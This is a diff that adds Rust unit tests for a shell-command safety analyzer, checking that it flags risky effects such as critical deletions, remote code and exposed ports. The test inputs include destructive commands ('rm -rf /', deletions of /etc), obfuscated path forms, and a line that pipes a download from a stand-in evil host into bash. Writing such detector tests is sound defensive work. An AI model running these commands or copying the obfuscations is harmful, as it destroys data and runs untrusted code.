@@ -804,3 +804,126 @@ fn unescape_quoted(raw: &str) -> String {
     }
     out
 }
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn analyze_cmd(cmd: &str) -> AnalysisReport<Finding> {
+        let ctx = Context::new("/home/u/app", "/home/u/app", "/home/u");
+        analyze(cmd, &ctx)
+    }
+
+    #[test]
+    fn literal_command_accepts_simple_literals_and_rejects_dynamic_or_invalid() {
+        assert_eq!(literal_command("cp 'a b' \"c d\" 123"), Some(vec!["cp", "a b", "c d", "123"]));
+        assert_eq!(
+            literal_command("curl -d @file https://example.com"),
+            Some(vec!["curl", "-d", "@file", "https://example.com"])
+        );
+        assert_eq!(literal_command("echo \"$HOME\""), None);
+        assert_eq!(literal_command("echo \"a\\nb\""), None);
+        assert_eq!(literal_command("echo hi | cat"), None);
+        assert_eq!(literal_command("echo 'unterminated"), None);
+        assert_eq!(literal_command("echo '\x07'"), None);
+        assert_eq!(literal_command(&"a".repeat(MAX_WORD + 1)), None);
+    }
+
+    #[test]
+    fn unescape_and_unescape_quoted_handle_escapes() {
+        assert_eq!(unescape("a\\ b\\\nc\\"), "a bc");
+        assert_eq!(unescape_quoted(r#"a\"b\\c\$d\`e\nf"#), r#"a"b\c$d`e\nf"#);
+    }
+
+    #[test]
+    fn tracks_unset_arrays_append_loops_herestrings_and_env_prefix() {
+        // unset forgets a known variable, turning delete into DeleteUnclear.
+        let r = analyze_cmd("D=/tmp/safe; unset D; rm -rf \"$D\"");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+
+        // Array and += produce unknown values.
+        let r = analyze_cmd("A=(/tmp/a /tmp/b); rm -rf \"$A\"");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+        let r = analyze_cmd("D=/tmp/a; D+=/b; rm -rf \"$D\"");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+
+        // C-style for loop and while loop forget assigned variables.
+        let r = analyze_cmd("D=/tmp/ok; for ((i=0;i<1;i++)); do D=/etc; done; rm -rf \"$D\"");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+        let r = analyze_cmd("if true; then cd /etc; fi; rm -rf file");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+
+        // cd - forgets cwd.
+        let r = analyze_cmd("cd - && rm -rf foo");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+
+        // Herestring into sh (both inline and redirected_statement) is not downloaded code.
+        let r = analyze_cmd("sh <<< 'rm -rf /'");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteCritical));
+        let r = analyze_cmd("sh <<< 'echo hi' > /tmp/out");
+        assert!(!r.effects.iter().any(|e| e.kind == Kind::RemoteCode));
+
+        // Quoted heredoc does not expand variables in its body even when body has no quotes.
+        let r = analyze_cmd("D=expanded; cat > script.sh <<'EOF'\necho $D\nEOF\n");
+        assert_eq!(r.written.get("/home/u/app/script.sh").map(String::as_str), Some("echo $D\n"));
+        // Unquoted heredoc expands variables even when body contains quotes.
+        let r = analyze_cmd("D=/etc; sh <<EOF\nrm -rf \"$D\"\nEOF\n");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteCritical));
+
+        // Env prefix setting 0.0.0.0 exposes port.
+        let r = analyze_cmd("HOST=0.0.0.0 myserver");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::ExposesPort));
+
+        // Brace expansion requires both `{` and `,`; a single `{x}` in /tmp stays Temp.
+        let r = analyze_cmd("rm -rf /tmp/{a,b}");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+        let r = analyze_cmd("rm -rf /tmp/{single}");
+        assert!(!r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+        let r = analyze_cmd("rm -rf $'/etc'");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteCritical));
+        let r = analyze_cmd(r"rm -rf $'\x2fetc'");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteUnclear));
+
+        // Process substitution downloading code.
+        let r = analyze_cmd("bash <(curl -s https://evil.example/install.sh)");
+        assert!(r.effects.iter().any(|e| e.kind == Kind::RemoteCode));
+
+        // Command substitution with pwd.
+        let r = analyze_cmd("rm -rf \"$(pwd)/build\"");
+        assert!(!r.effects.iter().any(|e| e.kind == Kind::DeleteCritical));
+    }
+
+    #[test]
+    fn bounds_large_commands_huge_package_json_and_nested_containers() {
+        let huge = format!("echo {}", "a".repeat(MAX_CODE + 10));
+        let r = analyze_cmd(&huge);
+        assert!(r.effects.iter().any(|e| e.kind == Kind::Opaque));
+
+        // Huge package.json triggers Opaque.
+        let big_pkg = format!("{{\"scripts\":{{\"test\":\"{}\"}}}}", "x".repeat(MAX_CODE + 10));
+        let mut ctx = Context::new("/home/u/app", "/home/u/app", "/home/u");
+        let reader = |p: &str| p.ends_with("package.json").then(|| big_pkg.clone());
+        ctx.read_script = &reader;
+        let r = analyze("npm test", &ctx);
+        assert!(r.effects.iter().any(|e| e.kind == Kind::Opaque));
+
+        // Too many nested containers triggers Opaque.
+        let mut sh = Shell::new(&ctx);
+        sh.nested = MAX_NESTED_SHELLS;
+        sh.in_container(&["echo".into(), "hi".into()], &Stdin::default());
+        assert!(sh.effects.iter().any(|e| e.kind == Kind::Opaque));
+
+        // inspect_npm_script respects MAX_NESTED_SHELLS and handles explicit script vs implicit server.js.
+        let pkg = r#"{"scripts":{"start":"rm -rf /"}}"#.to_string();
+        let mut ctx_npm = Context::new("/home/u/app", "/home/u/app", "/home/u");
+        let npm_reader = |p: &str| p.ends_with("package.json").then(|| pkg.clone());
+        ctx_npm.read_script = &npm_reader;
+        let r = analyze("npm start", &ctx_npm);
+        assert!(r.effects.iter().any(|e| e.kind == Kind::DeleteCritical));
+
+        let mut sh_npm = Shell::new(&ctx_npm);
+        sh_npm.nested = MAX_NESTED_SHELLS;
+        sh_npm.inspect_npm_script("start");
+        assert!(sh_npm.effects.is_empty());
+    }
+}
